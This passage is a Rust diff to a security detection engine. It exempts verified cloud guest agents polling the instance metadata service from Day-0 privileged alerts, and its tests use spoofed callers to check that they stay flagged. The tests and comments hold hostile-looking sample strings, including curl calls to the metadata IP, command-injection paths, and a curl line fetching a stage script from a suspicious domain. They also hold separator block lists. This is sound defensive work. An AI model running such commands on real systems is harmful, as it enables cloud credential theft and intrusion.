@@ -4056,6 +4056,249 @@ fn is_browser_net_process(proc_base: &str) -> bool {
     )
 }
 
+/// Well-known cloud VM guest/metadata daemons that routinely poll `169.254.169.254` (or AWS IPv6
+/// IMDS `fd00:ec2::254`) from minute 1 on Azure, AWS, GCP, Oracle, and DigitalOcean VMs.
+///
+/// Exempted ONLY from the Day-0 `EDGE_FLAG_PRIVILEGED` fast-path (when not running from an
+/// untrusted path and not mismatched against `file.path`) so brand-new cloud fleets do not flood
+/// SOC queues on Day 0. Shells, script engines, interactive session/tunnel proxies
+/// (`ssm-session-worker`), web workers (`powershell`, `w3wp`, `curl`, `python`, `node`, etc.),
+/// unknown callers, and spoofed binaries in user-writable paths still bypass warm-up as `imds:*`
+/// + `EDGE_FLAG_PRIVILEGED`.
+fn is_known_cloud_guest_imds_process(proc_base: &str) -> bool {
+    let base = proc_base.strip_suffix(".exe").unwrap_or(proc_base);
+    matches!(
+        base,
+        "windowsazureguestagent"
+            | "waappagent"
+            | "waagent"
+            | "walinuxagent"
+            | "himds"
+            | "azcmagent"
+            | "amazon-ssm-agent"
+            | "ssm-agent-worker"
+            | "ec2config"
+            | "ec2launch"
+            | "amazon-ec2-net-utils"
+            | "google_guest_agent"
+            | "google-guest-agent"
+            | "google_osconfig_agent"
+            | "google-osconfig-agent"
+            | "cloud-init"
+            | "azuremonitoragent"
+            | "monagentcore"
+            | "monagenthost"
+            | "monagentlauncher"
+            | "gc_linux_service"
+            | "oracle-cloud-agent"
+            | "do-agent"
+    )
+}
+
+/// Validate raw path/process-name hygiene (non-empty, no control bytes, no leading/trailing
+/// whitespace), strip at most one balanced outer `"` or `'` quote pair, and reject empty,
+/// whitespace-padded, unbalanced, mismatched, doubled, or embedded quotes.
+fn strip_single_balanced_outer_quotes(raw: &str) -> Option<&str> {
+    if raw.is_empty()
+        || raw.bytes().any(|b| b < 0x20 || b == 0x7f)
+        || raw != raw.trim()
+    {
+        return None;
+    }
+    let unquoted = if raw.len() >= 2
+        && ((raw.starts_with('"') && raw.ends_with('"'))
+            || (raw.starts_with('\'') && raw.ends_with('\'')))
+    {
+        &raw[1..raw.len() - 1]
+    } else {
+        raw
+    };
+    if unquoted.is_empty()
+        || unquoted != unquoted.trim()
+        || unquoted.contains('"')
+        || unquoted.contains('\'')
+    {
+        return None;
+    }
+    Some(unquoted)
+}
+
+/// Verify that a path-bearing process field resides under an explicit trailing-slash trusted
+/// system/cloud-agent install root, contains no UNC prefix, double slashes, stray colons/ADS,
+/// embedded quotes, control characters, or traversal/dot-whitespace segments, ends with a
+/// non-empty filename (not a trailing slash), AND its normalized executable basename BOTH
+/// matches `expected_base` and satisfies `is_known_cloud_guest_imds_process` (defeating
+/// `prctl(PR_SET_NAME)` / `argv[0]` and command-line multi-token spoofing).
+fn is_trusted_cloud_agent_path(raw_path: &str, expected_base: &str) -> bool {
+    let Some(unquoted) = strip_single_balanced_outer_quotes(raw_path) else {
+        return false;
+    };
+    let norm = unquoted.replace('\\', "/").to_ascii_lowercase();
+    if norm.starts_with("//") || norm.ends_with('/') || norm.contains("//") {
+        return false;
+    }
+    // Reject `:` anywhere except byte index 1 of a Windows drive prefix (`c:/...`) —
+    // defeats URLs (`http://`), second drive paths (`C:\Temp\...`), and NTFS ADS (`:stream`).
+    let is_windows_drive = norm.len() >= 3
+        && norm.as_bytes()[0].is_ascii_alphabetic()
+        && &norm.as_bytes()[1..3] == b":/";
+    let colon_scan_start = if is_windows_drive { 2 } else { 0 };
+    if norm[colon_scan_start..].contains(':') {
+        return false;
+    }
+    // On POSIX paths, no canonical cloud guest agent path contains whitespace (defeats
+    // multi-token command lines like `/usr/bin/python3 /tmp/waagent` or `/usr/bin/ waagent`).
+    if norm.starts_with('/') && norm.chars().any(char::is_whitespace) {
+        return false;
+    }
+    for seg in norm.split('/') {
+        if !seg.is_empty()
+            && (seg != seg.trim()
+                || seg.ends_with('.')
+                || seg.chars().all(|c| c == '.' || c.is_whitespace()))
+        {
+            return false;
+        }
+    }
+    const FLAT_POSIX_BIN_PREFIXES: &[&str] = &["/usr/bin/", "/usr/sbin/", "/sbin/", "/bin/"];
+    // Order more-specific Windows prefixes (like `google/compute engine/`) ahead of
+    // shorter vendor prefixes so `rest` contains zero legitimate spaces.
+    const TRUSTED_PREFIXES: &[&str] = &[
+        "c:/windowsazure/",
+        "c:/program files/windowsazure/",
+        "c:/program files/azure/",
+        "c:/program files/azureconnectedmachineagent/",
+        "c:/program files/azuremonitoragent/",
+        "c:/program files/azure monitor agent/",
+        "c:/program files/amazon/",
+        "c:/program files/google/compute engine/",
+        "c:/program files/google/",
+        "c:/program files/microsoft monitoring agent/",
+        "c:/program files (x86)/amazon/",
+        "c:/program files (x86)/google/compute engine/",
+        "c:/program files (x86)/google/",
+        "/usr/bin/",
+        "/usr/sbin/",
+        "/usr/libexec/",
+        "/usr/lib/",
+        "/sbin/",
+        "/bin/",
+        "/opt/aws/",
+        "/opt/microsoft/",
+        "/opt/azure/",
+        "/opt/google/",
+        "/snap/amazon-ssm-agent/",
+    ];
+    debug_assert!(TRUSTED_PREFIXES.iter().all(|p| p.ends_with('/')));
+    let Some(matched_prefix) = TRUSTED_PREFIXES.iter().copied().find(|p| norm.starts_with(p)) else {
+        return false;
+    };
+    let rest = &norm[matched_prefix.len()..];
+    if rest.is_empty() {
+        return false;
+    }
+    // Flat Linux bin directories must point directly to a top-level executable (no subdirs).
+    if FLAT_POSIX_BIN_PREFIXES.contains(&matched_prefix) && rest.contains('/') {
+        return false;
+    }
+    // Reject any whitespace or shell/cmd/NTFS-illegal command separators anywhere in `rest`
+    // (defeats Windows/POSIX multi-token & chained command lines like `powershell -f foo\waagent.exe`,
+    // `evil.exe&curl\waagent.exe`, `evil.exe,arg\waagent.exe`, `/opt/aws/evil;curl/waagent`, NBSP)
+    // AND reject any non-final segment ending in a Windows executable/script extension (defeats
+    // `evil.exe/c\waagent.exe` slash switches). Note `Program Files (x86)` is already consumed
+    // inside `matched_prefix`, so `(` / `)` never legitimately appear in `rest`.
+    if rest.chars().any(char::is_whitespace)
+        || rest.bytes().any(|b| {
+            matches!(
+                b,
+                b'&' | b'|'
+                    | b';'
+                    | b'<'
+                    | b'>'
+                    | b'?'
+                    | b'*'
+                    | b','
+                    | b'='
+                    | b'('
+                    | b')'
+                    | b'^'
+                    | b'`'
+                    | b'$'
+            )
+        })
+    {
+        return false;
+    }
+    const EXEC_EXTS: &[&str] = &[
+        ".exe", ".bat", ".cmd", ".com", ".ps1", ".vbs", ".js", ".msi", ".dll", ".scr", ".hta",
+        ".pif", ".jse", ".vbe", ".wsf", ".wsh",
+    ];
+    let mut segs = rest.split('/').peekable();
+    while let Some(seg) = segs.next() {
+        if segs.peek().is_some() && EXEC_EXTS.iter().any(|ext| seg.ends_with(ext)) {
+            return false;
+        }
+    }
+    let Some(path_base) = normalize_process_basename(unquoted) else {
+        return false;
+    };
+    path_base == expected_base && is_known_cloud_guest_imds_process(&path_base)
+}
+
+/// Evaluate whether an OCSF 4001 network event's process metadata represents a verified known
+/// cloud VM guest daemon. Inspects EVERY path-bearing process slot (`actor.process.*` and
+/// `process.*`) so split-field, conflicting-path, or non-normalizable spoofing always fails closed.
+fn is_verified_cloud_guest_imds_caller(root: &Map<String, Value>, net_proc_base: Option<&str>) -> bool {
+    let Some(base) = net_proc_base else {
+        return false;
+    };
+    if !is_known_cloud_guest_imds_process(base) {
+        return false;
+    }
+    let explicit_paths = [
+        get_str(root, &["actor", "process", "file", "path"]),
+        get_str(root, &["process", "file", "path"]),
+    ];
+    for p in explicit_paths.into_iter().flatten() {
+        if !p.is_empty() && !is_trusted_cloud_agent_path(p, base) {
+            return false;
+        }
+    }
+    let name_fields = [
+        get_str(root, &["actor", "process", "name"]),
+        get_str(root, &["actor", "process", "file", "name"]),
+        get_str(root, &["process", "name"]),
+        get_str(root, &["process", "file", "name"]),
+    ];
+    for raw in name_fields.into_iter().flatten() {
+        if raw.is_empty() {
+            continue;
+        }
+        if raw.bytes().any(|b| b < 0x20 || b == 0x7f) || raw != raw.trim() {
+            return false;
+        }
+        if raw.contains('/') || raw.contains('\\') {
+            if !is_trusted_cloud_agent_path(raw, base) {
+                return false;
+            }
+        } else {
+            let Some(unquoted) = strip_single_balanced_outer_quotes(raw) else {
+                return false;
+            };
+            if unquoted.chars().any(char::is_whitespace) {
+                return false;
+            }
+            let Some(other_base) = normalize_process_basename(unquoted) else {
+                return false;
+            };
+            if other_base != base || !is_known_cloud_guest_imds_process(&other_base) {
+                return false;
+            }
+        }
+    }
+    true
+}
+
 /// Extract up to 4 inline `http://`, `https://`, or `ftp://` (case-insensitive) destination hosts
 /// (registered domain or non-loopback `ip[:port]`) embedded inside a process command line so
 /// `apache2 -> curl -sS HTTPS://ajsd833.tk/stage.sh` emits `network.process_destination` even when
@@ -10209,6 +10452,8 @@ fn classify_edge_sequence_state(rel: BehaviorRelation, obj: &str, flags: u8) -> 
         BehaviorRelation::NetHostInternalLateral => {
             if lower.starts_with("imds:") {
                 Some(SEQ_STATE_IMDS)
+            } else if lower.starts_with("imds_agent:") {
+                None
             } else {
                 Some(SEQ_STATE_LATERAL)
             }
@@ -13690,6 +13935,10 @@ impl BehaviorDeltaAccumulator {
         } else {
             None
         };
+        let is_verified_cloud_guest_imds =
+            is_verified_cloud_guest_imds_caller(root, net_proc_base.as_deref());
+        let dst_ip_is_imds = get_str(root, &["dst_endpoint", "ip"])
+            .is_some_and(|ip| ip.trim().parse::<IpAddr>().is_ok_and(is_imds_ip));
 
         let src_ip_raw = get_str(root, &["src_endpoint", "ip"]);
         let src_ip_is_private_host = src_ip_raw.is_some_and(|ip| {
@@ -13801,7 +14050,12 @@ impl BehaviorDeltaAccumulator {
                     // NetProcessDestination (unless extreme DGA `perp >= 6.5`) to eliminate
                     // Day-14+ normal web browsing floods while keeping curl/wget/python/
                     // powershell/apache2/ncat/java/node LIVE non-shadow!
-                    let proc_dom_flags = if is_browser_net_process(proc_base) && perp < 6.5 {
+                    // Also guard verified cloud guest agents polling IMDS when a resolver/hostname
+                    // like `metadata.google.internal` is attached alongside `dst_endpoint.ip = 169.254.169.254`
+                    // (strictly gated on parsed IMDS IP so spoofed PTR on public C2 IPs stays live).
+                    let proc_dom_flags = if (is_browser_net_process(proc_base) && perp < 6.5)
+                        || (dst_ip_is_imds && is_verified_cloud_guest_imds)
+                    {
                         EDGE_FLAG_SHADOW | EDGE_FLAG_RUNTIME_SHADOW_GUARD
                     } else {
                         0
@@ -13961,9 +14215,14 @@ impl BehaviorDeltaAccumulator {
                         // IPs on standard web/DNS/NTP ports stays shadow so Windows Sysmon EID 3
                         // doesn't flood SOC queues; private/IMDS IPs, uncommon ports (:4352/:4444/
                         // :6379), and transfer/shell/LOLBin/web-server processes stay LIVE non-shadow!
-                        let proc_net_flags = if is_public_bare_ip
+                        let dst_is_imds = ip_s
+                            .trim()
+                            .parse::<IpAddr>()
+                            .is_ok_and(is_imds_ip);
+                        let proc_net_flags = if (is_public_bare_ip
                             && std_web_or_infra_port
-                            && !is_high_risk_net_process(proc_base)
+                            && !is_high_risk_net_process(proc_base))
+                            || (dst_is_imds && is_verified_cloud_guest_imds)
                         {
                             EDGE_FLAG_SHADOW | EDGE_FLAG_RUNTIME_SHADOW_GUARD
                         } else {
@@ -14124,9 +14383,14 @@ impl BehaviorDeltaAccumulator {
             if let Some(ip) = dst_ip_parsed {
                 if is_imds_ip(ip) {
                     let port = dst_port.unwrap_or(80);
-                    let obj = match net_proc_base.as_deref() {
-                        Some(proc_base) => format!("imds:{proc_base}->{ip}:{port}"),
-                        None => format!("imds:{ip}:{port}"),
+                    let (obj, imds_flags) = match net_proc_base.as_deref() {
+                        Some(proc_base) if is_verified_cloud_guest_imds => {
+                            (format!("imds_agent:{proc_base}->{ip}:{port}"), 0)
+                        }
+                        Some(proc_base) => {
+                            (format!("imds:{proc_base}->{ip}:{port}"), EDGE_FLAG_PRIVILEGED)
+                        }
+                        None => (format!("imds:{ip}:{port}"), EDGE_FLAG_PRIVILEGED),
                     };
                     self.record_edge(
                         BehaviorRelation::NetHostInternalLateral,
@@ -14135,7 +14399,7 @@ impl BehaviorDeltaAccumulator {
                         source_name,
                         ev_ts,
                         ingest_ts,
-                        EDGE_FLAG_PRIVILEGED,
+                        imds_flags,
                         vol_q,
                         0.0,
                         uid,
@@ -64310,5 +64574,1052 @@ mod tests {
                 assert_eq!(reducer.estimated_ram_bytes() - before, cap * 96);
             }
         }
+    }
+
+    #[test]
+    fn nan_6481_cloud_guest_imds_agents_stay_in_day0_warmup_while_shells_and_spoofed_paths_stay_privileged() {
+        let day0_ts = 1_785_000_000_000i64;
+        let budget = BehaviorLedgerBudget::from_tiers(
+            256 * 1024 * 1024,
+            32 * 1024 * 1024,
+            8_192,
+            64 * 1024 * 1024,
+            512 * 1024 * 1024,
+        );
+
+        // 1. Trusted Azure/AWS/GCP guest agents stay out of EDGE_FLAG_PRIVILEGED and Day-0 shadow bypass
+        let trusted_recs = vec![
+            make_custom_test_record(
+                day0_ts,
+                4001,
+                "windows_sysmon",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "az-vm-01" },
+                    "actor": {
+                        "process": {
+                            "name": "WindowsAzureGuestAgent.exe",
+                            "file": { "path": "C:\\WindowsAzure\\GuestAgent_2.7\\WindowsAzureGuestAgent.exe" }
+                        }
+                    },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "imds-az-agent" }
+                }),
+            ),
+            make_custom_test_record(
+                day0_ts + 1_000,
+                4001,
+                "linux_edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "aws-vm-01" },
+                    "actor": { "process": { "name": "/usr/bin/amazon-ssm-agent" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "imds-ssm-agent" }
+                }),
+            ),
+            // Stripped basename-only telemetry for google_guest_agent
+            make_custom_test_record(
+                day0_ts + 2_000,
+                4001,
+                "linux_edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "gcp-vm-01" },
+                    "actor": { "process": { "name": "google_guest_agent" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "imds-gcp-agent" }
+                }),
+            ),
+        ];
+
+        // 2. Shells, spoofed paths, traversal paths, and unknown callers MUST stay EDGE_FLAG_PRIVILEGED
+        let hostile_recs = vec![
+            make_custom_test_record(
+                day0_ts + 3_000,
+                4001,
+                "windows_sysmon",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "fs01" },
+                    "actor": {
+                        "process": {
+                            "name": "powershell.exe",
+                            "file": { "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe" }
+                        }
+                    },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "imds-ps" }
+                }),
+            ),
+            make_custom_test_record(
+                day0_ts + 4_000,
+                4001,
+                "linux_edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "app-01" },
+                    "actor": {
+                        "process": {
+                            "name": "waagent",
+                            "file": { "path": "/tmp/waagent" }
+                        }
+                    },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "imds-spoof-tmp" }
+                }),
+            ),
+            make_custom_test_record(
+                day0_ts + 5_000,
+                4001,
+                "linux_edr",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "app-02" },
+                    "actor": { "process": { "name": "/usr/bin/../../tmp/waagent" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "imds-spoof-trav" }
+                }),
+            ),
+            make_custom_test_record(
+                day0_ts + 6_000,
+                4001,
+                "vpc_flow",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "web-01" },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "imds-unknown-proc" }
+                }),
+            ),
+        ];
+
+        let trusted_delta = build_behavior_delta_from_records(
+            "imds-trusted",
+            "t-imds",
+            &trusted_recs,
+            budget,
+            0,
+            false,
+        );
+        for host in ["az-vm-01", "aws-vm-01", "gcp-vm-01"] {
+            let edge = trusted_delta
+                .edges
+                .iter()
+                .find(|e| e.relation == BehaviorRelation::NetHostInternalLateral && e.subject == host)
+                .unwrap_or_else(|| panic!("expected IMDS edge for {host}"));
+            assert!(
+                edge.object.starts_with("imds_agent:"),
+                "trusted cloud agent on {host} should use imds_agent: prefix, got {}",
+                edge.object
+            );
+            assert_eq!(
+                edge.flags & EDGE_FLAG_PRIVILEGED,
+                0,
+                "trusted cloud agent on {host} must NOT set EDGE_FLAG_PRIVILEGED"
+            );
+            assert_eq!(
+                classify_edge_sequence_state(
+                    BehaviorRelation::NetHostInternalLateral,
+                    &edge.object,
+                    edge.flags
+                ),
+                None,
+                "trusted cloud agent IMDS edge must not pollute sequence states"
+            );
+        }
+
+        let hostile_delta = build_behavior_delta_from_records(
+            "imds-hostile",
+            "t-imds",
+            &hostile_recs,
+            budget,
+            0,
+            false,
+        );
+        for host in ["fs01", "app-01", "app-02", "web-01"] {
+            let edge = hostile_delta
+                .edges
+                .iter()
+                .find(|e| e.relation == BehaviorRelation::NetHostInternalLateral && e.subject == host)
+                .unwrap_or_else(|| panic!("expected hostile IMDS edge for {host}"));
+            assert!(
+                edge.object.starts_with("imds:"),
+                "hostile/spoofed IMDS on {host} must keep imds: prefix, got {}",
+                edge.object
+            );
+            assert_ne!(
+                edge.flags & EDGE_FLAG_PRIVILEGED,
+                0,
+                "hostile/spoofed IMDS on {host} must set EDGE_FLAG_PRIVILEGED"
+            );
+            assert_eq!(
+                classify_edge_sequence_state(
+                    BehaviorRelation::NetHostInternalLateral,
+                    &edge.object,
+                    edge.flags
+                ),
+                Some(SEQ_STATE_IMDS)
+            );
+        }
+
+        // End-to-end Day-0 reducer test: trusted cloud agents emit ZERO non-shadow deviations on Day 0,
+        // while powershell/spoofed-tmp-waagent/unknown callers DO fire non-shadow privileged deviations!
+        let mut reducer = BehaviorLedgerReducer::new(BehaviorLedgerConfig {
+            budget,
+            ..Default::default()
+        });
+        let trusted_devs = reducer.fold_delta(&trusted_delta);
+        assert!(
+            trusted_devs
+                .iter()
+                .all(|d| d.shadow && !d.is_privileged_deviation()),
+            "Day-0 trusted cloud guest agents must never produce non-shadow or privileged deviations: {trusted_devs:?}"
+        );
+        let hostile_devs = reducer.fold_delta(&hostile_delta);
+        for host in ["fs01", "app-01", "app-02", "web-01"] {
+            assert!(
+                hostile_devs.iter().any(|d| d.subject == host
+                    && d.relation == BehaviorRelation::NetHostInternalLateral
+                    && !d.shadow
+                    && d.is_privileged_deviation()),
+                "Day-0 hostile/spoofed IMDS on {host} must fire non-shadow privileged deviation; got {hostile_devs:?}"
+            );
+        }
+
+        // Verify sibling NetProcessDestination for trusted cloud guest agent carries
+        // EDGE_FLAG_RUNTIME_SHADOW_GUARD so it does NOT emit SEQ_STATE_EXT_C2.
+        for host in ["az-vm-01", "aws-vm-01", "gcp-vm-01"] {
+            let p_edge = trusted_delta
+                .edges
+                .iter()
+                .find(|e| e.relation == BehaviorRelation::NetProcessDestination && e.subject == host)
+                .unwrap_or_else(|| panic!("expected sibling NetProcessDestination edge for {host}"));
+            assert_ne!(
+                p_edge.flags & EDGE_FLAG_RUNTIME_SHADOW_GUARD,
+                0,
+                "trusted cloud guest NetProcessDestination on {host} must carry EDGE_FLAG_RUNTIME_SHADOW_GUARD"
+            );
+            assert_eq!(
+                classify_edge_sequence_state(
+                    BehaviorRelation::NetProcessDestination,
+                    &p_edge.object,
+                    p_edge.flags
+                ),
+                None
+            );
+        }
+    }
+
+    #[test]
+    fn nan_6481_adversarial_imds_bypasses_and_day3_maturation() {
+        let base_ts = 1_785_100_000_000i64;
+        let budget = BehaviorLedgerBudget::from_tiers(
+            256 * 1024 * 1024,
+            32 * 1024 * 1024,
+            8_192,
+            64 * 1024 * 1024,
+            512 * 1024 * 1024,
+        );
+
+        let hostile_cases: Vec<(&str, serde_json::Value)> = vec![
+            // Prefix confusion without trailing slash
+            (
+                "prefix-az-evil",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "prefix-az-evil" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\AzureEvil\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-1" }
+                }),
+            ),
+            (
+                "prefix-snap-evil",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "prefix-snap-evil" },
+                    "actor": { "process": { "name": "google_guest_agent", "file": { "path": "/snap/google-cloud-evil/google_guest_agent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-2" }
+                }),
+            ),
+            // prctl(PR_SET_NAME) / argv[0] mismatch against trusted binary path
+            (
+                "prctl-curl",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "prctl-curl" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/curl" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-3" }
+                }),
+            ),
+            (
+                "prctl-dir-only",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "prctl-dir-only" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-4" }
+                }),
+            ),
+            // Split-field & conflicting-path spoofing across actor.process and process
+            (
+                "split-proc-path",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "split-proc-path" },
+                    "actor": { "process": { "name": "waagent" } },
+                    "process": { "file": { "path": "/tmp/waagent" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-5" }
+                }),
+            ),
+            (
+                "split-file-name",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "split-file-name" },
+                    "actor": { "process": { "name": "waagent", "file": { "name": "/tmp/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-6" }
+                }),
+            ),
+            (
+                "conflict-actor-name",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "conflict-actor-name" },
+                    "actor": { "process": { "name": "/tmp/waagent", "file": { "path": "/usr/bin/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-7" }
+                }),
+            ),
+            // AWS SSM port-forwarding tunnel worker MUST NOT be exempted
+            (
+                "ssm-port-fwd",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "ssm-port-fwd" },
+                    "actor": { "process": { "name": "/usr/bin/ssm-session-worker" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-8" }
+                }),
+            ),
+            // UNC, mixed-slash UNC, relative, Win32 trailing-space traversal, double .exe, web worker
+            (
+                "unc-mixed",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "unc-mixed" },
+                    "actor": { "process": { "name": "\\/evil/share/waagent.exe" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-9" }
+                }),
+            ),
+            (
+                "win32-space-trav",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win32-space-trav" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\.. \\Users\\Public\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-10" }
+                }),
+            ),
+            (
+                "win32-interleaved-dots",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "win32-interleaved-dots" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\.. .\\. .\\Users\\Public\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-10b" }
+                }),
+            ),
+            // Fail-closed non-normalizable split name fields (numeric, control char, quotes-only, redacted)
+            (
+                "nonnorm-numeric",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "nonnorm-numeric" },
+                    "actor": { "process": { "name": "waagent", "file": { "name": "1337" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-14" }
+                }),
+            ),
+            (
+                "nonnorm-ctrl",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "nonnorm-ctrl" },
+                    "actor": { "process": { "name": "waagent", "file": { "name": "curl\u{0007}" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-15" }
+                }),
+            ),
+            (
+                "nonnorm-quotes-name",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "nonnorm-quotes-name" },
+                    "actor": { "process": { "name": "waagent" } },
+                    "process": { "name": "\"\"" },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-16" }
+                }),
+            ),
+            (
+                "nonnorm-quotes-path",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "nonnorm-quotes-path" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "\"\"" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-17" }
+                }),
+            ),
+            (
+                "nonnorm-redacted",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "nonnorm-redacted" },
+                    "actor": { "process": { "name": "waagent", "file": { "name": "[redacted]" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-18" }
+                }),
+            ),
+            // Multi-token / command-line path spoofing (POSIX & Windows)
+            (
+                "cmdline-curl-url",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "cmdline-curl-url" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/curl http://169.254.169.254/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-19" }
+                }),
+            ),
+            (
+                "cmdline-py-tmp",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "cmdline-py-tmp" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/python3 /tmp/waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-20" }
+                }),
+            ),
+            (
+                "cmdline-lead-space",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "cmdline-lead-space" },
+                    "actor": { "process": { "name": "waagent", "file": { "path": "/usr/bin/ waagent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-21" }
+                }),
+            ),
+            (
+                "cmdline-win-args",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "cmdline-win-args" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Program Files\\Amazon\\evil.exe /c C:\\Temp\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-22" }
+                }),
+            ),
+            // User-writable Windows System32 subdirectories MUST stay privileged
+            (
+                "sys32-fxstmp",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "sys32-fxstmp" },
+                    "actor": { "process": { "name": "waagent.exe", "file": { "path": "C:\\Windows\\System32\\FxsTmp\\waagent.exe" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-23" }
+                }),
+            ),
+            (
+                "double-exe",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "double-exe" },
+                    "actor": { "process": { "name": "waagent.exe.exe" } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-11" }
+                }),
+            ),
+            (
+                "ipv6-imds-w3wp",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "ipv6-imds-w3wp" },
+                    "actor": { "process": { "name": "w3wp.exe" } },
+                    "dst_endpoint": { "ip": "fd00:ec2::254", "port": 80 },
+                    "metadata": { "uid": "adv-12" }
+                }),
+            ),
+            (
+                "ipv4-mapped-curl",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "ipv4-mapped-curl" },
+                    "actor": { "process": { "name": "/usr/bin/curl" } },
+                    "dst_endpoint": { "ip": "::ffff:169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-13" }
+                }),
+            ),
+            // Round 3 hardening vectors: non-flat POSIX subdirs, bare-name args, Windows
+            // non-.exe / NBSP / slash-switch command lines, ADS colons, /./, trailing dots,
+            // leading/trailing spaces, control chars, unbalanced/padded quotes, trailing slash.
+            (
+                "posix-nested-subdir",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "posix-nested-subdir" },
+                    "actor": { "process": { "name": "google_guest_agent", "file": { "path": "/usr/bin/sub/google_guest_agent" } } },
+                    "dst_endpoint": { "ip": "169.254.169.254", "port": 80 },
+                    "metadata": { "uid": "adv-24" }
+                }),
+            ),
+            (
+                "bare-name-args",
+                json!({
+                    "class_uid": 4001,
+                    "device": { "hostname": "bare-name-args" },
+                    "actor": { "process": { "name": "google_guest_agent", "file": { "name": "google_guest_agent --evil" } } },
